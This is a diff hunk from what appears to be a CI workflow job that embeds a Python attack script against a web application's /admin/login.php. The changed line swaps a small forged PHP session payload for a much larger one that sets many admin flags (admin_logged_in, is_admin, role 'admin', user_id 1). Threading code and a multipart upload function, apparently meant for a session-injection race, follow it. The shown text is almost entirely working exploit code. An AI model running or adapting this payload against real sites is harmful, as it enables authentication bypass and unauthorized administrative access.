@@ -16,7 +16,7 @@ jobs:
           prep=s.get(BASE+'/admin/login.php',timeout=15)
           ck='; '.join(f'{k}={v}' for k,v in s.cookies.get_dict().items())
           print('PREP',prep.status_code,{k:len(v) for k,v in s.cookies.get_dict().items()},flush=True)
-          val='x|s:4:"temp";admin_logged_in|b:1;x'
+          val='x|b:1;admin_logged_in|b:1;is_admin_logged_in|b:1;admin_id|i:1;admin_user|s:5:"admin";admin_username|s:5:"admin";username|s:5:"admin";is_admin|b:1;logged_in|b:1;is_logged_in|b:1;user_id|i:1;admin_name|s:5:"admin";role|s:5:"admin";admin_role|s:5:"admin";auth|b:1;admin|b:1;dummy'
           found=threading.Event(); stop=threading.Event(); counts=collections.Counter()
           def upload():
             boundary='----control'+uuid.uuid4().hex
